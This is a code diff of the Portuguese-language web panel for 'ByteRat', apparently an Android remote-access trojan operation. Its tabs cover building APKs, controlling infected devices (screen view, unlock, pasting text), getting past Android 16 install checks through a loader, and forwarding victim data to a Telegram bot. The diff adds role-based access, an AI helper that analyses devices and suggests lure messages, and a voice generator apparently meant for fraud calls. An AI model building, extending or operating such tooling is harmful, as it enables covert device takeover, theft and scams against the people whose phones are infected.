@@ -64,6 +64,7 @@
       <div class="brand">
         <img class="brand-mark" src="/assets/logo.png" alt="" width="38" height="38">
         <span class="brand-text"><span class="brand-num">ByteRat</span></span>
+        <span class="brand-ver" id="brandVer">v0.1</span>
       </div>
 
       <nav class="nav">
@@ -90,7 +91,7 @@
           </svg>
           Estatísticas
         </a>
-        <a class="nav-item" href="#settings" data-page="settings">
+        <a class="nav-item" href="#settings" data-page="settings" hidden>
           <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
             <circle cx="12" cy="12" r="3"/>
             <path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-4 0v-.09a1.65 1.65 0 0 0-1-1.51 1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1 0-4h.09a1.65 1.65 0 0 0 1.51-1 1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 2.83-2.83l.06.06a1.65 1.65 0 0 0 1.82.33h.01a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 4 0v.09a1.65 1.65 0 0 0 1 1.51h.01a1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82v.01a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z"/>
@@ -133,6 +134,24 @@
           </svg>
           Depuração
         </a>
+        <a class="nav-item" href="#news" data-page="news">
+          <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M4 22h16a2 2 0 0 0 2-2V4a2 2 0 0 0-2-2H8a2 2 0 0 0-2 2v16a2 2 0 0 1-2 2z"/>
+            <line x1="10" y1="7" x2="18" y2="7"/>
+            <line x1="10" y1="11" x2="18" y2="11"/>
+            <line x1="10" y1="15" x2="14" y2="15"/>
+          </svg>
+          Novidades
+        </a>
+        <a class="nav-item" href="#voice" data-page="voice">
+          <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"/>
+            <path d="M19 10v2a7 7 0 0 1-14 0v-2"/>
+            <line x1="12" y1="19" x2="12" y2="23"/>
+            <line x1="8" y1="23" x2="16" y2="23"/>
+          </svg>
+          Voz
+        </a>
         <a class="nav-item" href="#profile" data-page="profile">
           <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
             <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/>
@@ -140,18 +159,11 @@
           </svg>
           Perfil
         </a>
-        <a class="nav-item" href="/landing" target="_blank" rel="noopener">
-          <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-            <circle cx="12" cy="12" r="9"/>
-            <path d="M3 12h18M12 3a15 15 0 0 1 0 18M12 3a15 15 0 0 0 0 18"/>
-          </svg>
-          Landing
-        </a>
       </nav>
 
       <!-- Sidebar footer -->
       <div class="sidebar-bottom">
-        <!-- Usuário + saída -->
+        <!-- Current user + logout -->
         <div class="sidebar-user" id="sidebarUser">
           <div class="su-avatar" id="suAvatar">?</div>
           <div class="su-info">
@@ -235,7 +247,7 @@
         <button id="panelHudReset" class="panel-hud-reset" type="button" title="Restaurar posição original" aria-label="Restaurar posição original">&#8634;</button>
       </div>
 
-      <!-- ====== Aba: Build ====== -->
+      <!-- ====== Tab: Build ====== -->
       <section class="page" id="page-build">
         <h1 class="page-title">Compilação de APK</h1>
 
@@ -483,7 +495,7 @@
         </div>
       </section>
 
-      <!-- ====== Aba: Dispositivos ====== -->
+      <!-- ====== Tab: Devices ====== -->
       <section class="page" id="page-devices">
         <h1 class="page-title" id="devicesTitle">Dispositivos</h1>
 
@@ -583,7 +595,7 @@
                   <button class="scr-unlock-key scr-unlock-ok" id="scrSidebarUnlockBtn" type="button" style="flex:1">✓</button>
                 </div>
               </div>
-              <!-- Texto -->
+              <!-- Text to paste on the device -->
               <div class="scr-text-block">
                 <textarea class="scr-text-input" id="scrTextInput" placeholder="Texto para colar…" rows="4"></textarea>
                 <button class="scr-text-send" id="scrTextSend">Colar</button>
@@ -640,7 +652,7 @@
         </div>
       </div>
 
-      <!-- ====== Aba: Estatísticas ====== -->
+      <!-- ====== Tab: Statistics ====== -->
       <section class="page" id="page-stats">
         <h1 class="page-title">Estatísticas</h1>
 
@@ -718,9 +730,10 @@
         </div>
       </section>
 
-      <!-- ====== Aba: Configurações ====== -->
+      <!-- ====== Tab: Settings ====== -->
       <section class="page" id="page-settings">
         <h1 class="page-title">Configurações</h1>
+        <p class="settings-hint" id="settingsAdminHint" hidden>Telegram, chave de IA e verificação do Android 16 são exclusivos do proprietário.</p>
 
         <div class="card" id="cardServerUrl">
           <h2 class="card-title">Servidor</h2>
@@ -731,7 +744,7 @@
           <p class="settings-hint">Uma URL por linha. Os dispositivos recebem a lista via /remote-config e alternam de servidor em caso de falha. Vazio — apenas a URL base.</p>
         </div>
 
-        <div class="card">
+        <div class="card nav-owner-only" hidden>
           <h2 class="card-title">Verificação do Android 16</h2>
           <p class="settings-hint">O Android passou a conferir pacote + SHA-256 do certificado em instalações fora da Play Store. Instalação por ADB é isenta; pelo loader, não.</p>
           <ol class="help-steps">
@@ -742,20 +755,18 @@
           </ol>
         </div>
 
-        <div class="card" id="cardTgBot">
+        <div class="card nav-owner-only" id="cardTgBot" hidden>
           <h2 class="card-title">Bot do Telegram</h2>
-          <div class="form-grid">
+          <p class="settings-hint">O bot já está configurado. Cada usuário vincula o próprio chat pela aba <strong>Perfil</strong>; o proprietário recebe todos os dispositivos. O token fica só com você.</p>
+          <ol class="help-steps">
+            <li>Para criar ou trocar o bot, fale com <a href="https://t.me/BotFather" target="_blank" rel="noopener">@BotFather</a>, use <code>/newbot</code> e copie o token.</li>
+            <li>Cole o token abaixo e clique em <strong>Salvar</strong>.</li>
+            <li>Abra a aba <strong>Perfil</strong> e vincule seu próprio chat para receber os avisos.</li>
+          </ol>
+          <div class="form-grid" style="margin-top:14px;">
             <div class="form-group">
               <label class="label" for="tgTokenInput">Token do bot</label>
               <input type="text" id="tgTokenInput" placeholder="123456789:AA..." autocomplete="off" spellcheck="false">
-            </div>
-            <div class="form-group">
-              <label class="label" for="tgOwnerInput">ID do proprietário</label>
-              <input type="text" id="tgOwnerInput" placeholder="123456789" autocomplete="off" spellcheck="false">
-            </div>
-            <div class="form-group">
-              <label class="label" for="tgChatInput">ID TG / chat</label>
-              <input type="text" id="tgChatInput" placeholder="-1001234567890" autocomplete="off" spellcheck="false">
             </div>
             <div class="form-group">
               <label class="label" for="tgFallbackInput">Número reserva (caso não tenha sido extraído)</label>
@@ -770,35 +781,19 @@
             </label>
             <span class="weight-label">Enviar dados</span>
           </div>
+        </div>
 
-          <div class="weight-row">
-            <label class="switch">
-              <input type="checkbox" id="tgOnlyOwner" disabled>
-              <span class="switch-track"></span>
-            </label>
-            <span class="weight-label">Somente proprietário</span>
-          </div>
+        <div class="card nav-owner-only" id="cardTgLinks" hidden>
+          <h2 class="card-title">Chats vinculados</h2>
+          <p class="settings-hint">Revogar remove o vínculo; o usuário precisa gerar um novo código no Perfil.</p>
+          <div id="tgLinksTable"><span class="sms-note">Carregando…</span></div>
         </div>
 
         <div class="card">
           <h2 class="card-title">Tema do painel</h2>
           <div class="panel-theme-grid">
-            <label class="panel-theme-opt" data-theme="default">
-              <input type="radio" name="panelTheme" value="default" hidden>
-              <div class="panel-theme-preview theme-prev-default">
-                <div class="ptprev-bar"></div>
-                <div class="ptprev-body">
-                  <div class="ptprev-side"></div>
-                  <div class="ptprev-main">
-                    <div class="ptprev-card"></div>
-                    <div class="ptprev-card"></div>
-                  </div>
-                </div>
-              </div>
-              <span class="panel-theme-name">Padrão</span>
-            </label>
-            <label class="panel-theme-opt" data-theme="skeet">
-              <input type="radio" name="panelTheme" value="skeet" hidden>
+            <label class="panel-theme-opt active" data-theme="skeet">
+              <input type="radio" name="panelTheme" value="skeet" hidden checked>
               <div class="panel-theme-preview theme-prev-skeet">
                 <div class="ptprev-bar ptprev-rainbow"></div>
                 <div class="ptprev-body">
@@ -811,39 +806,7 @@
                   </div>
                 </div>
               </div>
-              <span class="panel-theme-name">Skeet</span>
-            </label>
-            <label class="panel-theme-opt" data-theme="terminal">
-              <input type="radio" name="panelTheme" value="terminal" hidden>
-              <div class="panel-theme-preview theme-prev-terminal">
-                <div class="ptprev-bar ptprev-bar-green"></div>
-                <div class="ptprev-body">
-                  <div class="ptprev-side ptprev-side-term"></div>
-                  <div class="ptprev-main">
-                    <div class="ptprev-card ptprev-card-term">
-                      <div class="ptprev-accent-term"></div>
-                    </div>
-                    <div class="ptprev-card ptprev-card-term"></div>
-                  </div>
-                </div>
-              </div>
-              <span class="panel-theme-name">Terminal</span>
-            </label>
-            <label class="panel-theme-opt" data-theme="cyber">
-              <input type="radio" name="panelTheme" value="cyber" hidden>
-              <div class="panel-theme-preview theme-prev-cyber">
-                <div class="ptprev-bar ptprev-bar-cyber"></div>
-                <div class="ptprev-body">
-                  <div class="ptprev-side ptprev-side-cyber"></div>
-                  <div class="ptprev-main">
-                    <div class="ptprev-card ptprev-card-cyber">
-                      <div class="ptprev-accent-cyber"></div>
-                    </div>
-                    <div class="ptprev-card ptprev-card-cyber"></div>
-                  </div>
-                </div>
-              </div>
-              <span class="panel-theme-name">Cyber</span>
+              <span class="panel-theme-name">Verde</span>
             </label>
             <label class="panel-theme-opt" data-theme="crimson">
               <input type="radio" name="panelTheme" value="crimson" hidden>
@@ -859,23 +822,7 @@
                   </div>
                 </div>
               </div>
-              <span class="panel-theme-name">Crimson</span>
-            </label>
-            <label class="panel-theme-opt" data-theme="midnight">
-              <input type="radio" name="panelTheme" value="midnight" hidden>
-              <div class="panel-theme-preview theme-prev-midnight">
-                <div class="ptprev-bar ptprev-bar-midnight"></div>
-                <div class="ptprev-body">
-                  <div class="ptprev-side ptprev-side-midnight"></div>
-                  <div class="ptprev-main">
-                    <div class="ptprev-card ptprev-card-midnight">
-                      <div class="ptprev-accent-midnight"></div>
-                    </div>
-                    <div class="ptprev-card ptprev-card-midnight"></div>
-                  </div>
-                </div>
-              </div>
-              <span class="panel-theme-name">Midnight</span>
+              <span class="panel-theme-name">Vermelho</span>
             </label>
           </div>
         </div>
@@ -949,16 +896,23 @@ class MainModule {
           </details>
         </div>
 
-        <div class="card">
-          <h2 class="card-title">Analisador de IA (NeAI)</h2>
+        <div class="card nav-owner-only" hidden>
+          <h2 class="card-title">Lina (IA)</h2>
           <div class="form-group">
-            <label class="label" for="aiKeyInput">Chave de API (neaiweb.com)</label>
+            <label class="label" for="aiKeyInput">Chave da Lina (opcional se estiver no .env)</label>
             <input type="text" id="aiKeyInput" placeholder="Sua chave" autocomplete="off" spellcheck="false">
           </div>
-          <p class="settings-hint">Chave para o funcionamento da aba "Análise de IA".</p>
+          <p class="settings-hint">A Lina analisa o dispositivo e sugere mensagens. Responde uma vez por hora por usuário.</p>
+          <div class="weight-row" style="margin-top:14px;">
+            <label class="switch">
+              <input type="checkbox" id="aiNoLimitToggle">
+              <span class="switch-track"></span>
+            </label>
+            <span class="weight-label">Modo de teste (sem limite)</span>
+          </div>
         </div>
 
-        <!-- ====== Cartão: Convites ByteRat (somente proprietário) ====== -->
+        <!-- ====== Card: ByteRat invites (owner only) ====== -->
         <div class="card nav-owner-only" id="cardInviteSettings">
           <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:16px; flex-wrap:wrap; gap:10px;">
             <div style="display:flex; align-items:center; gap:12px;">
@@ -1002,12 +956,8 @@ class MainModule {
                 <div class="form-group">
                   <label class="label" for="invTheme">Tema visual</label>
                   <select id="invTheme" class="cu-select">
-                    <option value="default" selected>Padrão (Cyber Luxury)</option>
-                    <option value="skeet">Skeet (Lime)</option>
-                    <option value="cyber">Cyberpunk (Neon Gold)</option>
-                    <option value="terminal">Terminal (Matrix CRT)</option>
-                    <option value="crimson">Crimson (Blood Ruby)</option>
-                    <option value="midnight">Midnight (Deep Blue)</option>
+                    <option value="skeet" selected>Verde</option>
+                    <option value="crimson">Vermelho</option>
                   </select>
                 </div>
                 <div class="form-group">
@@ -1043,7 +993,7 @@ class MainModule {
             </form>
           </div>
 
-          <!-- Lista convites -->
+          <!-- Created invites list -->
           <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:12px;">
             <div style="font-size:13px; font-weight:700; color:var(--text);">Lista de convites criados</div>
             <span id="invitesCountBadge" style="font-size:12px; color:var(--text-3); font-family:var(--mono);"></span>
@@ -1057,11 +1007,11 @@ class MainModule {
         <div class="settings-status" id="settingsStatus"></div>
       </section>
 
-      <!-- ====== Aba: Equipe ====== -->
+      <!-- ====== Tab: Team ====== -->
       <section class="page" id="page-team">
         <h1 class="page-title">Equipe</h1>
 
-        <!-- Estatísticas da equipe -->
+        <!-- Team statistics -->
         <div class="card" id="teamStatsCard" style="display:none">
           <h2 class="card-title">Estatísticas</h2>
           <div style="display:grid;grid-template-columns:repeat(4,1fr);gap:12px;">
@@ -1084,7 +1034,7 @@ class MainModule {
           </div>
         </div>
 
-        <!-- Criar / renomear equipe -->
+        <!-- Create / rename team -->
         <div class="card" id="teamNameCard">
           <h2 class="card-title">Nome da equipe</h2>
           <form id="teamNameForm" style="display:flex;gap:10px;align-items:flex-end;">
@@ -1096,13 +1046,13 @@ class MainModule {
           <div class="error-text" id="teamNameError" style="display:none;margin-top:8px"></div>
         </div>
 
-        <!-- Participantes -->
+        <!-- Member list -->
         <div class="card">
           <h2 class="card-title">Participantes</h2>
           <div id="teamMembersList"><span class="sms-note">Carregando…</span></div>
         </div>
 
-        <!-- Adicionar participante manualmente -->
+        <!-- Add a member by hand -->
         <div class="card" id="teamRegCard">
           <h2 class="card-title">Registrar participante</h2>
           <form id="teamRegForm">
@@ -1133,7 +1083,7 @@ class MainModule {
           </form>
         </div>
 
-        <!-- Convite link -->
+        <!-- Invite link -->
         <div class="card" id="teamInvCard">
           <h2 class="card-title">Convite para a equipe</h2>
           <div style="display:flex;gap:10px;align-items:flex-end;flex-wrap:wrap;margin-bottom:14px;">
@@ -1163,7 +1113,7 @@ class MainModule {
         </div>
       </section>
 
-      <!-- ====== Aba: Usuários ====== -->
+      <!-- ====== Tab: Users ====== -->
       <section class="page" id="page-users">
         <h1 class="page-title">Usuários</h1>
 
@@ -1243,7 +1193,7 @@ class MainModule {
         </div>
       </section>
 
-      <!-- ====== Aba: Logs ====== -->
+      <!-- ====== Tab: Logs ====== -->
       <section class="page" id="page-logs">
         <h1 class="page-title">Logs dos bivadores</h1>
         <div class="card">
@@ -1258,7 +1208,7 @@ class MainModule {
       </section>
 
 
-      <!-- ====== Aba: Perfil ====== -->
+      <!-- ====== Tab: Profile ====== -->
       <section class="page" id="page-profile">
         <h1 class="page-title">Perfil</h1>
         <div class="card">
@@ -1278,6 +1228,68 @@ class MainModule {
             <div class="stat-box"><div class="stat-val" id="profileWeek">—</div><div class="stat-lbl">Na semana</div></div>
           </div>
         </div>
+
+        <div class="card" id="cardTgBind">
+          <h2 class="card-title">Avisos no Telegram</h2>
+          <p class="settings-hint">Receba avisos dos dispositivos que você pode acessar. O vínculo é individual, leva menos de um minuto e pode ser desfeito quando quiser — sem depender do administrador.</p>
+
+          <div id="tgBindUnbound">
+            <ol class="help-steps tg-bind-steps">
+              <li><strong>Gere seu código</strong> no botão abaixo. Ele vale 10 minutos e só funciona uma vez.</li>
+              <li>Abra <a id="tgBindBotLink" href="#" target="_blank" rel="noopener">o bot</a> e toque em <strong>Iniciar</strong>.</li>
+              <li>Envie a mensagem <code id="tgBindCommand">/start CÓDIGO</code> com o código gerado.</li>
+            </ol>
+
+            <p class="settings-hint" id="tgBindNotBound" hidden></p>
+            <button class="btn btn-block" id="tgBindBtn" type="button">Gerar meu código</button>
+
+            <div id="tgBindCodeBox" hidden>
+              <div class="tg-bind-code" id="tgBindCode">—</div>
+              <a class="btn btn-block" id="tgBindOpen" href="#" target="_blank" rel="noopener">Abrir o bot no Telegram</a>
+              <div class="tg-bind-command-row">
+                <code id="tgBindCommandBox">/start CÓDIGO</code>
+                <button class="btn btn-mini btn-ghost" id="tgBindCopy" type="button">Copiar</button>
+              </div>
+              <p class="settings-hint" id="tgBindWait" aria-live="polite">Aguardando o vínculo… esta tela atualiza sozinha.</p>
+            </div>
+          </div>
+
+          <div id="tgBindBound" hidden>
+            <p class="settings-hint">Pronto: este perfil recebe avisos no chat <strong id="tgBindChat">—</strong>.</p>
+            <p class="settings-hint">Para parar, envie <code>/stop</code> no bot ou use o botão abaixo. Você pode vincular outro chat quando quiser.</p>
+            <button class="btn btn-block btn-ghost" id="tgBindUnbind" type="button">Desvincular chat</button>
+          </div>
+        </div>
+      </section>
+
+      <section class="page" id="page-voice">
+        <h1 class="page-title">Voz</h1>
+        <p class="settings-hint">Escreva até 50 palavras, escolha a voz e ouça o áudio. São 15 vozes por dia.</p>
+        <div class="card">
+          <div class="form-group">
+            <label class="label" for="ttsText">Texto <span id="ttsWords" class="tts-count">0/50</span></label>
+            <textarea id="ttsText" rows="4" maxlength="400" placeholder="Cole aqui o texto que vira áudio"></textarea>
+          </div>
+          <div class="form-grid" style="margin-top:12px;">
+            <div class="form-group">
+              <label class="label" for="ttsVoice">Voz</label>
+              <select id="ttsVoice">
+                <option value="feminina">Feminina</option>
+                <option value="masculina">Masculina</option>
+              </select>
+            </div>
+          </div>
+          <button class="btn btn-block" id="ttsBtn" type="button">Gerar voz</button>
+          <p class="settings-hint" id="ttsLeft"></p>
+          <p class="settings-hint" id="ttsStatus" aria-live="polite"></p>
+          <audio id="ttsAudio" controls hidden></audio>
+        </div>
+      </section>
+
+      <section class="page" id="page-news">
+        <h1 class="page-title">Novidades</h1>
+        <p class="settings-hint news-intro">Toda atualização importante entra aqui com uma nova versão e texto simples. A versão atual aparece no topo da barra lateral.</p>
+        <div id="newsList"><span class="sms-note">Carregando…</span></div>
       </section>
 
       <section class="page" id="page-debug">
@@ -1379,23 +1391,11 @@ class MainModule {
           <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:12px; gap:8px; flex-wrap:wrap;">
             <span style="font-size:12px; color:var(--text-3); font-weight:600;">Tema visual do cartão:</span>
             <div id="modalThemeSwitch" style="display:inline-flex; gap:6px; background:rgba(255,255,255,0.04); padding:4px; border-radius:10px; border:1px solid var(--border);">
-              <button type="button" class="btn btn-mini btn-ghost modal-theme-btn active" data-theme="default" style="font-size:11.5px; padding:4px 9px; display:inline-flex; align-items:center; gap:5px;">
-                <svg viewBox="0 0 24 24" width="12" height="12" fill="none" stroke="currentColor" stroke-width="2"><polygon points="6 3 18 3 22 9 12 21 2 9 6 3"/></svg> Padrão
-              </button>
-              <button type="button" class="btn btn-mini btn-ghost modal-theme-btn" data-theme="skeet" style="font-size:11.5px; padding:4px 9px; display:inline-flex; align-items:center; gap:5px;">
-                <svg viewBox="0 0 24 24" width="12" height="12" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="8"/><line x1="12" y1="2" x2="12" y2="6"/><line x1="12" y1="18" x2="12" y2="22"/><line x1="2" y1="12" x2="6" y2="12"/><line x1="18" y1="12" x2="22" y2="12"/></svg> Skeet
-              </button>
-              <button type="button" class="btn btn-mini btn-ghost modal-theme-btn" data-theme="cyber" style="font-size:11.5px; padding:4px 9px; display:inline-flex; align-items:center; gap:5px;">
-                <svg viewBox="0 0 24 24" width="12" height="12" fill="none" stroke="currentColor" stroke-width="2"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"/></svg> Cyber
-              </button>
-              <button type="button" class="btn btn-mini btn-ghost modal-theme-btn" data-theme="terminal" style="font-size:11.5px; padding:4px 9px; display:inline-flex; align-items:center; gap:5px;">
-                <svg viewBox="0 0 24 24" width="12" height="12" fill="none" stroke="currentColor" stroke-width="2"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg> Terminal
+              <button type="button" class="btn btn-mini btn-ghost modal-theme-btn active" data-theme="skeet" style="font-size:11.5px; padding:4px 9px; display:inline-flex; align-items:center; gap:5px;">
+                <svg viewBox="0 0 24 24" width="12" height="12" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="8"/><line x1="12" y1="2" x2="12" y2="6"/><line x1="12" y1="18" x2="12" y2="22"/><line x1="2" y1="12" x2="6" y2="12"/><line x1="18" y1="12" x2="22" y2="12"/></svg> Verde
               </button>
               <button type="button" class="btn btn-mini btn-ghost modal-theme-btn" data-theme="crimson" style="font-size:11.5px; padding:4px 9px; display:inline-flex; align-items:center; gap:5px;">
-                <svg viewBox="0 0 24 24" width="12" height="12" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 2l3.09 6.26L22 9.27l-5 4.87 1.18 6.88L12 17.77l-6.18 3.25L7 14.14 2 9.27l6.91-1.01L12 2z"/></svg> Crimson
-              </button>
-              <button type="button" class="btn btn-mini btn-ghost modal-theme-btn" data-theme="midnight" style="font-size:11.5px; padding:4px 9px; display:inline-flex; align-items:center; gap:5px;">
-                <svg viewBox="0 0 24 24" width="12" height="12" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/></svg> Midnight
+                <svg viewBox="0 0 24 24" width="12" height="12" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 2l3.09 6.26L22 9.27l-5 4.87 1.18 6.88L12 17.77l-6.18 3.25L7 14.14 2 9.27l6.91-1.01L12 2z"/></svg> Vermelho
               </button>
             </div>
           </div>
@@ -1539,8 +1539,15 @@ class MainModule {
         document.getElementById('suRole').textContent = roleLabel(u.role);
         const av = document.getElementById('suAvatar');
         if (av) av.textContent = displayName.charAt(0).toUpperCase();
-        if (u.role === 'owner' && location.hash.replace('#', '') === 'settings' && typeof loadInvitesList === 'function') {
+        const hash = location.hash.replace('#', '');
+        // A common role may land here through a bookmarked #settings hash.
+        if (hash === 'settings' && u.role !== 'owner' && u.role !== 'admin') {
+          location.hash = 'devices';
+          return;
+        }
+        if (u.role === 'owner' && hash === 'settings' && typeof loadInvitesList === 'function') {
           loadInvitesList();
+          loadTgLinks();
         }
       } catch (_) {
         window.location.href = '/login';
@@ -1558,20 +1565,19 @@ class MainModule {
       // The build tab is hidden from workers and bivadores.
       document.querySelector('.nav-item[data-page="build"]').hidden = (role === 'worker' || role === 'vbiver');
       // Settings are hidden from workers and bivadores.
-      document.querySelector('.nav-item[data-page="settings"]').hidden = (role === 'worker' || role === 'vbiver');
-      // Usuários — owner + admin.
+      // Settings carry server and Telegram secrets; owner and admin only.
+      document.querySelector('.nav-item[data-page="settings"]').hidden = (role !== 'owner' && role !== 'admin');
+      // Users entry: owner and admin only.
       document.querySelectorAll('.nav-role-users').forEach(el => el.hidden = (role !== 'owner' && role !== 'admin'));
-      // Logs — owner + admin.
+      // Logs entry: owner and admin only.
       document.querySelectorAll('.nav-role-logs').forEach(el => el.hidden = (role !== 'owner' && role !== 'admin'));
       // Only the owner may create users.
       document.querySelectorAll('.nav-owner-only').forEach(el => el.hidden = (role !== 'owner'));
       // Team access: team owner (can_team) or team member (team_id).
       document.querySelectorAll('.nav-team-only').forEach(el => el.hidden = !(u.can_team || u.team_id));
-      // Hide the server URL and Bot do Telegram token from trafegadores.
-      const _csu = document.getElementById('cardServerUrl');
-      const _ctg = document.getElementById('cardTgBot');
-      if (_csu) _csu.hidden = (role === 'trafer');
-      if (_ctg) _ctg.hidden = (role === 'trafer');
+      // Admins see why the owner-only cards are missing from the page.
+      const settingsHint = document.getElementById('settingsAdminHint');
+      if (settingsHint) settingsHint.hidden = (role !== 'admin');
     }
 
     document.getElementById('logoutBtn').addEventListener('click', async () => {
@@ -1590,12 +1596,141 @@ class MainModule {
       logs: document.getElementById('page-logs'),
       debug: document.getElementById('page-debug'),
       profile: document.getElementById('page-profile'),
+      voice: document.getElementById('page-voice'),
+    news: document.getElementById('page-news'),
     };
+    /* ---------- "Voice" page ---------- */
+    var ttsURL = '';
+
+    function ttsCountWords() {
+      const n = document.getElementById('ttsText').value.trim().split(/\s+/).filter(Boolean).length;
+      document.getElementById('ttsWords').textContent = n + '/50';
+      document.getElementById('ttsWords').classList.toggle('over', n > 50);
+      return n;
+    }
+
+    async function loadTts() {
+      try {
+        const r = await fetch('/api/tts');
+        if (!r.ok) return;
+        const d = await r.json();
+        document.getElementById('ttsLeft').textContent = 'Restam ' + d.left + ' de ' + d.daily + ' hoje.';
+      } catch (_) {}
+    }
+
+    document.getElementById('ttsText').addEventListener('input', ttsCountWords);
+
+    document.getElementById('ttsBtn').addEventListener('click', async () => {
+      const btn = document.getElementById('ttsBtn');
+      const status = document.getElementById('ttsStatus');
+      const text = document.getElementById('ttsText').value.trim();
+      if (ttsCountWords() > 50) {
+        status.textContent = 'Corte para 50 palavras.';
+        return;
+      }
+      btn.disabled = true;
+      status.textContent = 'Gerando…';
+      try {
+        const r = await fetch('/api/tts', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ text, voice: document.getElementById('ttsVoice').value }),
+        });
+        if (!r.ok) {
+          const e = await r.json().catch(() => ({}));
+          throw new Error(e.error || 'Falha ao gerar a voz');
+        }
+        if (ttsURL) URL.revokeObjectURL(ttsURL);
+        ttsURL = URL.createObjectURL(await r.blob());
+        const audio = document.getElementById('ttsAudio');
+        audio.src = ttsURL;
+        audio.hidden = false;
+        audio.play().catch(() => {});
+        status.textContent = 'Pronto.';
+        loadTts();
+      } catch (e) {
+        status.textContent = e.message;
+      } finally {
+        btn.disabled = false;
+      }
+    });
+
+    /* ---------- "News" page ---------- */
+    // Add each important commit as a new version at the top. Keep it plain:
+    // no internal jargon, one bullet per user-visible change. Version scale:
+    // small 0.1.x patch, medium higher patch, large 0.2.0+. Ask the operator.
+    const PANEL_VERSIONS = [
+      {
+        version: '0.1.6',
+        date: '2026-12-03',
+        title: 'Build sem serviço separado',
+        items: [
+          'O build não depende mais de um serviço extra no computador do painel.',
+          'A opção “Bypass de prestígio” saiu do formulário; o instalador e o APK normal continuam iguais.',
+          'O botão “Baixar com bypass” não aparece mais.',
+        ],
+      },
+      {
+        version: '0.1.5',
+        date: '2026-12-03',
+        title: 'Lina, voz no painel e tela mais leve',
+        items: [
+          'A assistente do painel agora se chama Lina e usa uma IA mais nova.',
+          'A Lina analisa o aparelho e também sugere mensagens para o tráfego.',
+          'Cada pessoa tem direito a uma resposta por hora.',
+          'Em Configurações, o modo de teste libera respostas sem espera.',
+          'Nova aba Voz: até 50 palavras, voz masculina ou feminina e 15 áudios por dia.',
+          'A troca de papel de parede ficou mais confiável, inclusive com fotos grandes.',
+          'A visualização de tela descarta quadros atrasados e usa uma imagem mais leve.',
+        ],
+      },
+      {
+        version: '0.1',
+        date: '2026-12-03',
+        title: 'Painel consolidado e avisos no Telegram',
+        items: [
+          'O painel abre direto no login, sem página de divulgação no meio.',
+          'Cada pessoa agora vincula o próprio Telegram pelo Perfil, com código de uso único e tutorial na tela — sem depender do administrador.',
+          'O bot usa o nome e a foto do ByteRat, com mensagens em português.',
+          'Ao excluir um usuário, o chat dele é desvinculado na hora.',
+          'Contas organizadas: um administrador e dois operadores, com convites antigos limpos.',
+          'Base preparada para a assistente Lina e para a saída do BytePass.',
+        ],
+      },
+    ];
+
+    document.getElementById('brandVer').textContent = 'v' + PANEL_VERSIONS[0].version;
+
+    function loadNews() {
+      const wrap = document.getElementById('newsList');
+      if (!wrap) return;
+      const newest = PANEL_VERSIONS[0];
+      if (newest) document.getElementById('brandVer').textContent = 'v' + newest.version;
+      wrap.innerHTML = PANEL_VERSIONS.map((v, idx) => {
+        const when = v.date.split('-').reverse().join('/');
+        const badge = idx === 0 ? '<span class="news-badge">Atual</span>' : '';
+        return '<div class="news-entry">' +
+          '<div class="news-head">' +
+            `<span class="news-ver">v${escHtml(v.version)}</span>` +
+            `<span class="news-title">${escHtml(v.title)}</span>` + badge +
+            `<span class="news-date">${when}</span>` +
+          '</div>' +
+          '<ul class="news-items">' + v.items.map(i => `<li>${escHtml(i)}</li>`).join('') + '</ul>' +
+        '</div>';
+      }).join('');
+    }
+
     const navItems = document.querySelectorAll('.nav-item');
 
     function route() {
       let hash = location.hash.replace('#', '');
       if (!pages[hash]) hash = 'devices';
+      const role = window.currentUser && window.currentUser.role;
+      // Common roles must not open settings even through a direct hash.
+      if (hash === 'settings' && role && role !== 'owner' && role !== 'admin') {
+        location.hash = 'devices';
+        return;
+      }
 
       navItems.forEach(a => a.classList.toggle('active', a.dataset.page === hash));
 
@@ -1613,15 +1748,19 @@ class MainModule {
       if (hash === 'users') loadUsersPage();
       if (hash === 'logs') loadLogs();
       if (hash === 'debug') startDebugTab();
-      if (hash === 'profile') loadProfile();
-      if (hash === 'settings' && typeof loadInvitesList === 'function' && window.currentUser && window.currentUser.role === 'owner') loadInvitesList();
+      if (hash === 'profile') { loadProfile(); loadTgBind(); }
+      else tgBindStopPolling();
+      if (hash === 'news') loadNews();
+      if (hash === 'voice') loadTts();
+      if (hash === 'settings') {
+        if (typeof loadInvitesList === 'function' && window.currentUser && window.currentUser.role === 'owner') loadInvitesList();
+        loadTgLinks();
+      }
       if (hash === 'team') loadTeamPage();
